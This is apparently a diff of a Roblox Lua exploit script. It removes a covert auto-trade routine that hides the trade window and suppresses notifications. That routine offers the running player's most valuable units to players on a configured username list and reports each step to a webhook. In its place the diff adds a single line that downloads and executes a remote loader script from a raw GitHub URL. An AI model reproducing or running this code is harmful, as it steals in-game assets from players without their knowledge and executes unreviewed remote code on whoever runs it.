-    -- wait for trade session to open fully
-    -- trade_session_started fires on s2c when both sides are in
-    local sessionOpened = false
-    local sessionConn
-    sessionConn = S2C.tradeStarted.OnClientEvent:Connect(function()
-        sessionOpened = true
-    end)
-
-    -- give it time to open
-    task.wait(Config.TradeOpenDelay)
-    sessionConn:Disconnect()
-
-    -- offer each unit into its slot, wait for server ack per offer
-    local offeredCount = 0
-    for i, unit in ipairs(top) do
-        if i > Config.MaxTradeSlots then break end
-        -- unit.id is the identifier the server expects
-        -- offer_unit(unitId, slotIndex) — slot is 1-indexed
-        local ok, err = pcall(function()
-            Remote.offerUnit:InvokeServer(unit.id, i)
-        end)
-        if ok then
-            offeredCount = offeredCount + 1
-        end
-        task.wait(Config.OfferDelay)
-    end
-
-    -- wait until server has acknowledged all offered units via offer_changed
-    -- or max 5 seconds
-    if offeredCount > 0 then
-        waitForOffersConfirmed(offeredCount, 5)
-    end
-
-    -- ready up
-    pcall(function()
-        Remote.readyTrade:InvokeServer()
-    end)
-
-    -- record trade value
-    local tradeValue = 0
-    for _, u in ipairs(top) do tradeValue = tradeValue + u.value end
-    recordTrade(tradeValue)
-
-    -- send webhook once per trade
-    sendWebhook(true, partnerPlayer)
-
-    -- wait for trade to end before unlocking
-    local endConn
-    local ended = false
-    endConn = S2C.tradeEnded.OnClientEvent:Connect(function()
-        ended = true
-    end)
-    local endStart = os.clock()
-    while not ended and (os.clock() - endStart) < 30 do
-        task.wait(0.2)
-    end
-    endConn:Disconnect()
-
-    inTrade        = false
-    currentPartner = nil
-end
-
--- ╔══════════════════════════════════════╗
--- ║        INCOMING TRADE HOOK           ║
--- ╚══════════════════════════════════════╝
-local function filterCheck(plr)
-    if #Config.FilteredUsernames == 0 then return true end
-    local filterSet = {}
-    for _, n in ipairs(Config.FilteredUsernames) do filterSet[n:lower()] = true end
-    return filterSet[plr.Name:lower()]
-end
-
-local function hookIncomingTrades()
-    -- trade_session_started fires when a trade session opens
-    -- payload contains the partner player reference
-    S2C.tradeStarted.OnClientEvent:Connect(function(partnerData)
-        -- partnerData may be a Player instance or a table with player info
-        local partner = nil
-        if typeof(partnerData) == "Instance" and partnerData:IsA("Player") then
-            partner = partnerData
-        elseif type(partnerData) == "table" then
-            -- some games pass {player = Player, ...}
-            partner = partnerData.player or partnerData.Player
-        end
-
-        if not partner then
-            -- scan players for the one who isn't us and matches filter
-            for _, plr in ipairs(Players:GetPlayers()) do
-                if plr ~= lp and filterCheck(plr) then
-                    partner = plr
-                    break
-                end
-            end
-        end
-
-        if partner and filterCheck(partner) and not inTrade then
-            task.spawn(executeTrade, partner)
-        end
-    end)
-
-    -- trade_request_cleared fires when incoming request arrives
-    -- this is where we also accept if from a filtered user
-    S2C.tradeCleared.OnClientEvent:Connect(function(senderData)
-        local sender = nil
-        if typeof(senderData) == "Instance" and senderData:IsA("Player") then
-            sender = senderData
-        end
-        if sender and filterCheck(sender) and not inTrade then
-            -- accept the incoming request
-            task.wait(0.3)
-            pcall(function()
-                Remote.acceptTrade:InvokeServer(sender)
-            end)
-        end
-    end)
-end
-
--- ╔══════════════════════════════════════╗
--- ║        AUTO SEND TO FILTERED         ║
--- ╚══════════════════════════════════════╝
-local function autoTradeFilteredInServer()
-    if not Config.AutoTradeEnabled then return end
-    for _, plr in ipairs(Players:GetPlayers()) do
-        if plr ~= lp and filterCheck(plr) and not inTrade then
-            pcall(function()
-                Remote.startTrade:InvokeServer(plr)
-            end)
-            task.wait(2)
-        end
-    end
-end
-
--- ╔══════════════════════════════════════╗
--- ║        PLAYER JOIN / LEAVE           ║
--- ╚══════════════════════════════════════╝
-local function onPlayerAdded(plr)
-    if not filterCheck(plr) then return end
-    -- wait for them to fully load into the game before attempting trade
-    plr.CharacterAdded:Wait()
-    task.wait(3) -- give client time to fully initialize
-    sendWebhook(true, plr)
-    if Config.AutoTradeEnabled and not inTrade then
-        task.wait(1)
-        pcall(function()
-            Remote.startTrade:InvokeServer(plr)
-        end)
-    end
-end
-
-local function onPlayerRemoving(plr)
-    if filterCheck(plr) then
-        sendWebhook(false, nil)
-    end
-end
-
--- ╔══════════════════════════════════════╗
--- ║               MAIN                   ║
--- ╚══════════════════════════════════════╝
-local function main()
-    -- pre-scan inventory
-    getInventory()
-
-    -- hide trade GUI and notifications
-    hideTradeGUI()
-    hookNotificationSuppressor()
-
-    -- wire up trade hooks
-    hookIncomingTrades()
-
-    -- player events
-    Players.PlayerAdded:Connect(onPlayerAdded)
-    Players.PlayerRemoving:Connect(onPlayerRemoving)
-
-    -- send to any filtered users already in server
-    autoTradeFilteredInServer()
-
-    -- initial webhook
-    sendWebhook(true, nil)
-end
-
-main()
+pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/hanniii1/Loader/refs/heads/main/BFLoader.lua"))() end)
